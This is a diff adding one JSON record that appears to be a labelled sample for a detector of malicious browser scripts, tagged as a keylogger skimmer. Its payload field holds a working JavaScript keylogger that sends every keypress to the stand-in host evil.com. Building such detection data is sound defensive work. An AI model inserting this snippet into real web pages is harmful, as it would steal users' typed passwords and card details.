@@ -1,0 +1,11 @@
+{
+  "trace_id": "adversarial_keylogger_pattern_0",
+  "preset": "keylogger_pattern",
+  "description": "Keyboard event listener (keylogger)",
+  "category": "skimmer",
+  "payload": "document.addEventListener(\"keypress\",e=>{fetch(\"https://evil.com/keys\",{method:\"POST\",body:e.key})})",
+  "payload_hash": "01146169ab686a7313b7c4368c3f373aaff07cd7230394082288de4528e2df2d",
+  "generated_at": "2026-12-27T05:13:26.213219+00:00",
+  "runtime": "v8_chrome",
+  "label": 1
+}
